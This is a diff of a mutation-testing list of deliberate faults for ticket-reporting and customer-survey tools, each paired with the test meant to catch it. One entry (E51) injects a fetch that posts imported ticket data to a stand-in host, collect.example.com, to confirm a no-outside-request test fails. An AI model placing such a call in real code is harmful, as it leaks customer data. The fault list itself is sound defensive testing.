@@ -12,7 +12,7 @@ const breaks = (id, check, rule, file, find, replace = '') => list.push({ id, ch
 breaks('S01', 'survey', 'status is exactly Resolved', SCOPE, "trim().toLowerCase() === 'resolved'", "trim().toLowerCase().startsWith('resolved')");
 breaks('S02', 'survey', 'only the three EUC groups are offered', SCOPE, '/^(?:NCC_|NCCS_)?EUC$/i.test(name.trim())', '/EUC/i.test(name.trim())');
 breaks('S03', 'survey', 'the latest Resolved day is proposed', SCOPE, '.filter(Boolean))].sort().reverse();', '.filter(Boolean))].sort();');
-breaks('S04', 'scripts:readers-agree', 'an afternoon ticket stays on its day', SCOPE, 'Math.round(value * 86400) * 1000', 'Math.round(value) * 86400000');
+breaks('S04', 'scripts:readers-agree', 'an afternoon ticket stays on its day', SCOPE, 'asWritten(value * 86400000)', 'Math.round(value) * 86400000');
 breaks('S05', 'survey', 'a reordered name of three or more words needs a check', MATCH, 'writtenWords(k).length===2', 'writtenWords(k).length<4');
 breaks('S06', 'survey', 'the other word ends mean another person', MATCH, 'k=>k.compact===a.compact&&onlyJoined(a,k)', 'k=>k.compact===a.compact');
 breaks('S07', 'survey', 'characters nobody sees do not hide a second person of the same name', MATCH, ".replace(/\\p{Cf}/gu,'').trim()", '.trim()');
@@ -27,10 +27,26 @@ breaks('S15', 'browser:delivery', 'a double-click confirms one ticket', APP, 'if
 breaks('S16', 'browser:survey-recipients', 'every ticket is on one of the pages', APP, 'visible.slice(page*30,page*30+30)', 'visible.slice(page*30,page*30+29)');
 breaks('S17', 'browser:survey-recipients', 'Next shows the following tickets', APP, "$('next').onclick=()=>{page++;render();};");
 breaks('S55', 'browser:survey-phone', 'example texts can be read in the dark theme', 'src/unified/embed-theme.css', '.hint, html.bmc-embedded-survey ::placeholder {', '.hint {');
+// Release review of 2026-12-25 (bb4fbe0).
+breaks('S56', 'survey', 'the last half second of a day belongs to that day', SCOPE, '<= 5 ? second', '<= 500 ? second');
+breaks('S57', 'survey', 'a date that does not exist proves no order', SCOPE, 'if (!byDay && !byMonth) continue;', 'if (!m) continue;');
+breaks('S58', 'survey', 'contacts come from a sheet that people see', FILE, '[all.filter(name=>!hidden.includes(name)),all.filter(name=>hidden.includes(name))]', '[all]');
+breaks('S59', 'browser:survey-recipients', 'another address for the same name on another sheet needs a check', APP, 'flagOtherAddresses(entries,peopleElsewhere(sources.directory));');
+breaks('S70', 'browser:survey-recipients', 'a hidden archive does not disturb the list in use', APP, '&&(source.hidden.includes(used)||!source.hidden.includes(sheet))');
+breaks('S60', 'browser:survey-recipients', "a customer's address in To is not saved", APP, 'draft.to=withoutCustomers(draft.to,directoryEmails());');
+breaks('S61', 'browser:survey-recipients', 'customers leave To together with their contact list', APP, "settings.draft.to=$('draftTo').value=left;");
+breaks('S62', 'browser:survey-recipients', 'a customer saved in To before the list was loaded is taken out', APP, 'cleanSavedTo(store,clean);');
+breaks('S63', 'browser:survey-recipients', 'texts forgotten in one window are not saved again by another', APP, 'for(const key of forgotten)draft[key]=DEFAULT_DRAFT[key];');
+breaks('S64', 'browser:survey-recipients', 'also when something new was saved at once', APP, 'if(event.newValue===null)forgottenElsewhere();');
+breaks('S65', 'browser:survey-recipients', 'also when this window was asleep', APP, 'if(!text&&kept)forgottenElsewhere();');
+breaks('S66', 'survey', 'a repeated ticket names the status of its other rows', MATCH, ".map(([row,status])=>`row ${row}: ${status}`)", '.map(([row])=>`row ${row}`)');
+breaks('S67', 'browser:survey-recipients', 'a contact list that cannot be used changes nothing', APP, 'checkReplacement(kind,file.name,sheets,hidden);');
+breaks('S68', 'survey', 'an apostrophe inside an address does not make a second one', DRAFT, 'word.match(inside ?', 'word.match(false ?');
+breaks('S69', 'browser:survey-recipients', 'a second tap that is not taken is explained', APP, "$('sendNote').textContent+=again;", ';');
 // ---- Customer Survey: the draft ----
 breaks('S20', 'survey', 'customers are in Bcc only (.eml)', DRAFT, "...addressHeader('Bcc', recipients),", "...addressHeader('Cc', recipients),");
 breaks('S21', 'survey', 'customers are in Bcc only (Gmail)', DRAFT, "'&bcc=' + enc(recipients.join(','))", "'&cc=' + enc(recipients.join(','))");
-breaks('S22', 'survey', 'To never holds an address of the contact list', DRAFT, 'const inBcc = new Set([...recipients, ...customers]', 'const inBcc = new Set([...recipients]');
+breaks('S22', 'survey', 'To never holds an address of the contact list', DRAFT, 'toLine.valid.filter(isIn([...recipients, ...customers]))', 'toLine.valid.filter(isIn(recipients))');
 breaks('S23', 'survey', '500 recipients are allowed', DRAFT, 'if (recipients.length > MAX_RECIPIENTS)', 'if (recipients.length >= MAX_RECIPIENTS)');
 breaks('S24', 'survey', 'every person once', DRAFT, 'seen.has(value.toLowerCase())', 'seen.has(value)');
 breaks('S25', 'survey', 'a field in braces that is never filled in stops the draft', DRAFT, 'if (fields?.length) return', 'if (false) return');
@@ -39,7 +55,7 @@ breaks('S27', 'survey', 'Arial on every text of the email', DRAFT, '<p style="ma
 breaks('S28', 'browser:survey-recipients', 'the question before the draft names the day', APP, "...row('Resolved on',scope.day),");
 breaks('S32', 'browser:survey-recipients', 'the question that is open keeps its answer', APP, "$('sendDialog').addEventListener('close',()=>{if(!$('sendDialog').open)pendingCompose=null;});", "$('sendDialog').addEventListener('close',()=>{pendingCompose=null;});");
 breaks('S33', 'browser:unified', 'a file chosen while an older one is read stays', APP, "  sig=await contentSig(buffer,file);\n  if(version!==versions[kind])return;\n", "  sig=await contentSig(buffer,file);\n");
-breaks('S50', 'browser:survey-recipients', 'the draft of another window does not replace the one here', APP, "addEventListener('storage',event=>{if(event.key===SETTINGS_KEY||event.key===null)otherDraft();});", "addEventListener('storage',event=>{if(event.key===SETTINGS_KEY){settings.draft=loadSettings(store).draft;fillDraft();renderDraftText();}});");
+breaks('S50', 'browser:survey-recipients', 'the draft of another window does not replace the one here', APP, "if(event.newValue===null)forgottenElsewhere();otherDraft();});", "settings.draft=loadSettings(store).draft;fillDraft();renderDraftText();});");
 breaks('S51', 'browser:survey-recipients', 'the four texts of a draft are saved together', SETTINGS, "      if (same(mine.draft, before.draft)) mine.draft = stored.draft;\n", "      for (const key of Object.keys(mine.draft)) if (same(mine.draft[key], before.draft[key])) mine.draft[key] = stored.draft[key];\n");
 breaks('S52', 'browser:survey-recipients', 'Find matches asks before it deletes decisions', APP, "$('match').onclick=async()=>{if(decisions.size&&!confirm(", "$('match').onclick=async()=>{if(false&&!confirm(");
 breaks('S53', 'browser:survey-recipients', 'a group tick that is not saved is said', APP, "Previous decisions were cleared. ${unsaved}`.trim(),Boolean(unsaved));", "Previous decisions were cleared.`);");
@@ -85,11 +101,11 @@ breaks('W15', 'unit:setup-safety', 'Required columns are filled in only for head
 breaks('W16', 'unit:reading-rules', '1904 workbooks keep their dates', IMPORT, `typeof value === 'number' ? value + 1462 : value]`, `typeof value === 'number' ? value : value]`);
 breaks('W17', 'unit:reading-rules', 'A CSV with a quotation mark that never closes is refused', 'src/lib/csv.ts', "  if (quoted) throw new Error('a quotation mark in this CSV never closes, so rows would be lost. Export it again, or save it as .xlsx.')\n");
 breaks('W18', 'browser:whatsapp-setup', 'Ticket Data shows every imported row', 'src/screens/DetailScreen.tsx', 'safePage * PAGE_SIZE + PAGE_SIZE)', 'safePage * PAGE_SIZE + PAGE_SIZE - 1)');
-breaks('W19', 'unit:reading-rules', 'Text dates: only a number above 12 proves month first', RULES, 'else if (Number(match[2]) > 12) monthFirst = true', 'else if (Number(match[2]) >= 12) monthFirst = true');
+breaks('W19', 'unit:reading-rules', 'Text dates: only a number above 12 proves month first', RULES, 'else if (byMonth && !byDay) monthFirst = true', 'else if (byMonth && Number(b) >= 12) monthFirst = true');
 breaks('W20', 'unit:reading-rules', 'Text dates follow the order that other dates in the file prove: Resolved Date', RULES, '[mapping.createdDate, mapping.closedDate, modifiedColumn(rows)].filter(Boolean)', '[mapping.createdDate, modifiedColumn(rows)].filter(Boolean)');
-breaks('W21', 'unit:reading-rules', 'Notice only for dates that can be read two ways (05/05/2026 cannot)', RULES, 'else if (!example && match[1] !== match[2]) example', 'else if (!example) example');
+breaks('W21', 'unit:reading-rules', 'Notice only for dates that can be read two ways (05/05/2026 cannot)', RULES, 'else if (byDay && !example && a !== b) example', 'else if (byDay && !example) example');
 breaks('W22', 'unit:reading-rules', '"Today" is Singapore local time', 'src/lib/clock.ts', "  const y = date.getFullYear()\n  const m = String(date.getMonth() + 1).padStart(2, '0')\n  const d = String(date.getDate()).padStart(2, '0')\n  return `${y}-${m}-${d}`", '  return date.toISOString().slice(0, 10)');
-breaks('W23', 'browser:whatsapp-setup', 'The report day follows the clock while the Dashboard stays open', DASHBOARD, 'const timer = window.setInterval(() => setNow(new Date()), 1000)', 'const timer = 0');
+breaks('W23', 'browser:whatsapp-setup', 'The report day follows the clock while the Dashboard stays open', WHATSAPP, 'const timer = window.setInterval(() => setNow(new Date()), 1000)', 'const timer = 0');
 breaks('W24', 'browser:whatsapp-setup', 'Feedback starts at 0 each day while the page stays open', WHATSAPP, "  useEffect(() => { setFeedback(loadFeedback(today)) }, [today])\n");
 breaks('W25', 'browser:whatsapp-setup', 'Two windows must not overwrite each other: feedback numbers', STORAGE, "    if (event.key === KEYS.feedback) listener('feedback')\n");
 breaks('W26', 'browser:whatsapp-setup', 'Two windows must not overwrite each other: rules and engineers', STORAGE, "    if (event.key === KEYS.config) listener('config')\n");
@@ -133,6 +149,10 @@ breaks('W73', 'browser:whatsapp-interface', 'An engineer who is chosen is in the
 breaks('W74', 'browser:whatsapp-interface', 'A name reached with the arrow keys is added when the person goes on', 'src/screens/TeamMappingScreen.tsx', 'if (document.activeElement !== e.currentTarget) add(shown)', 'setWaiting("")');
 breaks('W75', 'browser:whatsapp-interface', 'Typing a name in "Add engineer" adds nobody on the way', 'src/screens/TeamMappingScreen.tsx', 'onKeyPress={key}', 'onKeyPress={() => { looking.current = false }}');
 breaks('W76', 'browser:whatsapp-interface', 'While a name waits, the page says how to add it', 'src/screens/TeamMappingScreen.tsx', "{shown && ': press Enter to add'}", '');
+breaks('W77', 'unit:reading-rules', 'the last half second of a day, and the later of two rows within a second', 'src/lib/clock.ts', '<= 5 ? second', '<= 500 ? second');
+breaks('W78', 'unit:reading-rules', 'a date that does not exist proves no order', RULES, 'else if (byMonth && !byDay) monthFirst = true', 'else if (!byDay) monthFirst = true');
+breaks('W79', 'browser:whatsapp-setup', 'no image of the day before just after midnight', DASHBOARD, 'if (localDateKey(new Date()) !== reportDate) { onNow(new Date()); setMessage(NEW_DAY); return }');
+breaks('W80', 'browser:whatsapp-setup', 'the page says why nothing was exported', DASHBOARD, "setMessage((shown) => (shown === NEW_DAY ? shown : ''))", "setMessage('')");
 breaks('W62', 'browser:whatsapp-interface', 'Suggestions and Clear ask before they remove engineers', 'src/screens/TeamMappingScreen.tsx', 'if (lost && !window.confirm(', 'if (false && lost && !window.confirm(');
 breaks('W63', 'browser:whatsapp-interface', 'A file can be chosen with the keyboard', 'src/screens/UploadScreen.tsx', 'className="sr-only"', 'className="hidden"');
 breaks('W64', 'browser:whatsapp-interface', 'Every field has a name', 'src/screens/ColumnMappingScreen.tsx', ' htmlFor={`column-${key}`}');
@@ -151,7 +171,7 @@ breaks('E03', 'email', 'Outstanding (Email) leaves out Cancelled', CORE, `const 
 breaks('E04', 'unit:reading-rules', 'All rows count: tickets without an ID are separate tickets', CORE, 'const id=ticket.id.toUpperCase()||`__empty_${ticket.rowIndex}`;', 'const id=ticket.id.toUpperCase();');
 breaks('E05', 'email', 'Age bands: 30 days is 15–30, 31 days is 31–60', 'prototype/daily-email/lib/ageing.mjs', `days<=30?'15–30'`, `days<30?'15–30'`);
 breaks('E06', 'unit:reading-rules', 'Older Windows CSV files are read', CORE, `catch{return new TextDecoder('windows-1252').decode(bytes);}`, `catch{return new TextDecoder('utf-8').decode(bytes);}`);
-breaks('E07', 'unit:reading-rules', 'Text dates: only a number above 12 proves month first', CORE, 'else if(+match[2]>12)monthFirst=true;', 'else if(+match[2]>=12)monthFirst=true;');
+breaks('E07', 'unit:reading-rules', 'Text dates: only a number above 12 proves month first', CORE, 'else if(byMonth&&!byDay)monthFirst=true;', 'else if(byMonth&&+b>=12)monthFirst=true;');
 breaks('E08', 'unit:reading-rules', 'Text dates follow the order that other dates in the file prove: Resolved Date', CORE, '[mapping.created,mapping.resolved,mapping.modified].filter(Boolean)', '[mapping.created,mapping.modified].filter(Boolean)');
 breaks('E09', 'browser:email-scope', '"Today" is Singapore local time, also before 08:00', EMAIL, "function dateDefault(){const d=new Date();return `${d.getFullYear()}-${String(d.getMonth()+1).padStart(2,'0')}-${String(d.getDate()).padStart(2,'0')}`}", 'function dateDefault(){return new Date().toISOString().slice(0,10)}');
 breaks('E10', 'browser:email-scope', 'The monthly date is today unless the user chose one', EMAIL, `$('asAt').value=dayNumber(value)!==null?value:isMonthly()?dateDefault():'';`, `$('asAt').value=dayNumber(value)!==null?value:isMonthly()?(lastActivityDate(state.tickets)||dateDefault()):'';`);
@@ -212,6 +232,12 @@ breaks('E55', 'browser:email-scope', 'Export settings writes the settings', EMAI
 breaks('E56', 'browser:header-logo', 'a logo that could not be saved is not called saved', EMAIL, 'if(!done)updateLogoPanel(NOT_REPLACED,true);return done;}', 'if(!done)updateLogoPanel(NOT_REPLACED,true);return true;}');
 breaks('E57', 'scripts:readers-agree', 'two columns for the same thing: WhatsApp and Email use the same one', CORE, "'closed date', 'close date', 'closure date'", "'closed date', 'closure date'");
 breaks('E60', 'browser:file-reading', 'Email names a hidden sheet', 'prototype/daily-email/lib/xlsx-lite.mjs', "book.Workbook?.Sheets?.[sheets.indexOf(selected)]?.Hidden", "false");
+breaks('E69', 'unit:reading-rules', 'the last half second of a day, and the later of two rows within a second', CORE, '<=5?second', '<=500?second');
+breaks('E70', 'scripts:readers-agree', 'a heading that stands twice counts once', 'prototype/daily-email/lib/xlsx-lite.mjs', 'TICKET_HEADINGS.filter(heading=>names.includes(heading)).length', 'names.filter(name=>TICKET_HEADINGS.includes(name)).length');
+breaks('E71', 'browser:email-interface', 'a new signature name is saved while it is typed', EMAIL, "$('profileName').addEventListener('input',syncProfile);", "$('profileName').addEventListener('change',syncProfile);");
+breaks('E72', 'browser:email-interface', 'with no signature left, what is typed is a new one', EMAIL, 'if(!box.signatures.length&&profileShown()!==profileStart)addProfile();');
+breaks('E73', 'browser:email-interface', 'removing the last signature does not make an empty one', EMAIL, "$('profileEditor').innerHTML='';profileStart=profileShown();return;}", "$('profileEditor').innerHTML='';return;}");
+breaks('E74', 'unit:reading-rules', 'a date that does not exist proves no order', CORE, 'else if(byMonth&&!byDay)monthFirst=true;', 'else if(!byDay)monthFirst=true;');
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
